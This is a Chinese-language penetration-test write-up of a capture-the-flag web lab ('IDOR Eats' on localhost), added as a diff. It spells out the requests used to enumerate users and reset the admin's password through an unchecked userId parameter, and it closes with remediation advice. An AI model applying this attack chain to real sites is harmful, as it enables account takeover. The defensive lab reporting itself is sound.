@@ -1,0 +1,207 @@
+# 餐厅平台 IDOR 漏洞渗透测试报告
+
+## 1. 概述
+
+| 项目 | 内容 |
+|------|------|
+| 目标地址 | http://127.0.0.1:32855/ |
+| 测试时间 | 2026-12-04 14:12 - 14:43 |
+| 测试类型 | Web 应用渗透测试 - 越权漏洞 (IDOR) |
+| 测试结论 | 成功利用 IDOR 漏洞获取管理员权限并提取 Flag |
+| 获取 Flag | `flag{faba79b5-8a02-43ad-aea8-e28cf8fd9024}` |
+
+## 2. 目标应用指纹
+
+| 属性 | 值 |
+|------|-----|
+| Web 服务器 | Apache/2.4.41 (Ubuntu) |
+| 后端语言 | PHP |
+| 前端框架 | Bootstrap 5.3.3 + jQuery 3.6.0 |
+| 认证方式 | PHP 原生 Session (PHPSESSID Cookie) |
+| API 风格 | RESTful AJAX，响应格式 JSON |
+| 应用名称 | IDOR Eats |
+
+## 3. 漏洞发现摘要
+
+本次测试确认目标应用存在 2 个高危 IDOR 漏洞和 1 个中危信息泄露问题：
+
+| 编号 | 漏洞类型 | 受影响端点 | 严重程度 | 已上报 RISK |
+|------|----------|-----------|----------|-------------|
+| V-01 | IDOR 越权读取 | GET /api/get_favorite_restaurants.php?userId= | High | 是 |
+| V-02 | IDOR 越权写入 | POST /api/change_password.php (userId 参数) | High | 是 |
+| V-03 | 敏感信息泄露 | GET /profile.php (admin 登录后) | Medium | 是 |
+
+## 4. 测试执行过程
+
+### 4.1 注册低权限测试账户 (Task 1-1)
+
+**目标**: 创建攻击者初始立足点。
+
+**操作**:
+- GET /register.php 确认注册表单字段为 username、email、password，实际提交目标为 AJAX 端点 POST /api/register.php。
+- POST /api/register.php 提交 `username=testuser1&email=test1@test.com&password=Test123!`。
+- 响应 HTTP 200 + `{"success":true,"message":"Registration successful."}`。
+
+**结果**: 成功创建低权限测试账户 testuser1 / Test123!。
+
+### 4.2 登录获取认证凭据 (Task 1-2)
+
+**目标**: 获取可用于后续越权测试的 Session Cookie。
+
+**操作**:
+- POST /api/login.php 提交 `username=testuser1&password=Test123!`。
+- 响应 HTTP 200 + `Set-Cookie: PHPSESSID=c99fu2pk5c1h8mn81n3urn0q6g; path=/`。
+- 携带 PHPSESSID 访问 /index.php 返回 200 OK，确认会话有效。
+
+**结果**: 获取有效认证凭据 `PHPSESSID=c99fu2pk5c1h8mn81n3urn0q6g`，对应账户 testuser1。
+
+### 4.3 登录后应用结构与参数分析 (Task 1-3)
+
+**目标**: 系统性识别 IDOR 候选参数点。
+
+**操作**:
+- GET /profile.php 携带认证 Cookie，返回完整页面 HTML。
+- 解析 JavaScript 源码，发现两个关键接口：
+  1. `GET /api/get_favorite_restaurants.php?userId=13` — userId 由前端 JS 硬编码注入
+  2. `POST /api/change_password.php` — body 含 `userId:13`，同样由前端硬编码
+
+**结果**: 确认当前用户 userId=13，识别出 `userId` 参数在两个接口中由客户端传递，服务端极可能未做归属校验。
+
+### 4.4 IDOR 越权读取验证 (Task 1-4-1)
+
+**目标**: 验证收藏餐厅接口是否存在越权读取。
+
+**操作与结果**:
+
+| 请求 | 响应 | 结论 |
+|------|------|------|
+| GET /api/get_favorite_restaurants.php?userId=1 | success:true, username="not_that_easy", 8家餐厅 | IDOR 确认 |
+| GET /api/get_favorite_restaurants.php?userId=0 | 无数据 | 边界探测 |
+| GET /api/get_favorite_restaurants.php?userId=2 | success:true, username="user1", 3家餐厅 | IDOR 确认 |
+| GET /api/get_favorite_restaurants.php?userId=7 | success:true, username="admin", 3家餐厅 | 关键发现：admin 为 userId=7 |
+
+**结论**: IDOR 越权读取漏洞确认。所有响应中未直接包含 flag，userId=1 的 username "not_that_easy" 为明确干扰提示。
+
+### 4.5 IDOR 密码重置利用 (Task 1-4-2)
+
+**目标**: 利用密码修改接口篡改 userId 重置目标用户密码。
+
+**操作**:
+- POST /api/change_password.php，携带 Cookie `PHPSESSID=c99fu2pk5c1h8mn81n3urn0q6g`，body:
+  ```
+  oldPassword=Test123!&newPassword=Attacker123!&confirmPassword=Attacker123!&userId=1
+  ```
+- 响应: `{"success":true,"message":"Password changed successfully."}`
+
+**后续验证**:
+- 使用 not_that_easy / Attacker123! 登录成功（userId=1 密码已被篡改）
+- 遍历 profile.php、index.php、favorites、search 均未发现 flag
+
+**结论**: IDOR 写入漏洞确认（服务端仅校验 oldPassword 与当前 session 用户密码的匹配性，不校验 userId 归属）。但 flag 不在 userId=1 的数据中。
+
+### 4.6 备选向量探索与最终利用 (Task 1-5)
+
+**目标**: 针对真正 admin 账户 (userId=7) 执行完整攻击链。
+
+**操作**:
+
+**Step 1** — 首次尝试重置 userId=7 密码失败：
+```
+POST /api/change_password.php
+oldPassword=Test123!&newPassword=AdminPass1!&confirmPassword=AdminPass1!&userId=7
+响应: {"success":false,"message":"Old password is incorrect."}
+```
+原因分析：当前 session 代表 userId=1（密码已被改为 Attacker123!），服务端校验 oldPassword 与 session 用户密码的匹配性。
+
+**Step 2** — 使用正确的 oldPassword 重试成功：
+```
+POST /api/change_password.php
+oldPassword=Attacker123!&newPassword=AdminPass1!&confirmPassword=AdminPass1!&userId=7
+响应: {"success":true,"message":"Password changed successfully."}
+```
+
+**Step 3** — 以 admin 身份登录：
+```
+POST /api/login.php
+username=admin&password=AdminPass1!
+响应: {"success":true,"message":"Login successful."}
+```
+
+**Step 4** — 携带 admin session 访问 profile.php：
+```
+GET /profile.php
+Cookie: PHPSESSID=c99fu2pk5c1h8mn81n3urn0q6g
+```
+
+响应 HTML 中包含隐藏元素：
+```html
+<div class="alert alert-info mt-3" id="ctf-flag">
+    <strong>FLAG:</strong> flag{faba79b5-8a02-43ad-aea8-e28cf8fd9024}
+</div>
+```
+
+**结论**: Flag 成功获取。flag 仅在 admin 登录后以隐藏 div 形式存在于 profile.php 中，普通用户页面不含此字段。
+
+### 4.7 漏洞整理与 RISK 记录输出 (Task 1-6)
+
+通过 cybersecurity-risk 工具完成 3 条结构化风险记录上报：
+
+1. **收藏餐厅接口越权读取** (IDOR Read via Favorites API) — High
+2. **密码修改接口越权写入** (IDOR Write via Change Password API) — High
+3. **管理员 Profile 页面隐藏 Flag 信息泄露** (Hidden CTF Flag in Admin Profile Page) — Medium
+
+## 5. 完整攻击链
+
+```
+注册 testuser1 (userId=13)
+    |
+    v
+登录获取 PHPSESSID
+    |
+    v
+分析 /profile.php 发现 userId 参数
+    |
+    v
+篡改 GET /api/get_favorite_restaurants.php?userId=1..7 枚举用户
+    |  发现 userId=7 为 admin
+    v
+POST /api/change_password.php 篡改 userId=7 重置密码为 AdminPass1!
+    |
+    v
+POST /api/login.php 以 admin/AdminPass1! 登录
+    |
+    v
+GET /profile.php 读取隐藏 div 获取 FLAG
+```
+
+## 6. 技术细节分析
+
+### 6.1 服务端认证逻辑缺陷
+
+`/api/change_password.php` 接口的校验逻辑：
+- 仅校验请求中 `oldPassword` 是否与当前 session 用户的密码匹配
+- 不校验请求中 `userId` 是否属于当前 session 用户
+- 直接以 `userId` 参数定位目标用户并更新其密码
+
+这意味着任何已认证用户只需知道自己的密码，即可重置任意 userId 对应的用户密码。
+
+### 6.2 干扰项设计
+
+userId=1 的 username 为 "not_that_easy"，明确提示攻击者该账户虽可被接管但并非目标。真正的 admin 账户为 userId=7。
+
+### 6.3 Session 复用行为
+
+服务端在用户登录时复用已有 PHPSESSID（不生成新 session ID），因此攻击者在整个利用链中始终使用同一个 Cookie 值。
+
+## 7. 修复建议
+
+| 漏洞 | 建议措施 |
+|------|----------|
+| IDOR 越权 (userId 参数) | 服务端必须从 session 中推导当前用户身份，禁止信任客户端传入的 userId；或在处理前校验 session 用户与目标 userId 的归属关系 |
+| 密码修改缺少归属校验 | change_password 接口应校验 oldPassword 与目标 userId 的密码匹配（而非 session 用户），并拒绝非本人修改请求 |
+| 敏感数据前端渲染 | flag 或敏感信息不应通过 HTML 明文渲染到客户端；即使仅 admin 可见，也应通过后端鉴权接口返回而非嵌入页面 |
+| Session 管理 | 登录成功后应 regenerate session ID，防止 session fixation 和复用攻击 |
+
+## 8. 结论
+
+本次渗透测试成功验证目标应用存在的 IDOR 漏洞链，从低权限注册账户出发，通过参数篡改实现任意用户数据读取与密码重置，最终获取管理员权限并提取 Flag。核心根因为服务端对用户身份标识参数（userId）缺少归属校验，违反最小权限原则和 OWASP A01 (Broken Access Control)。
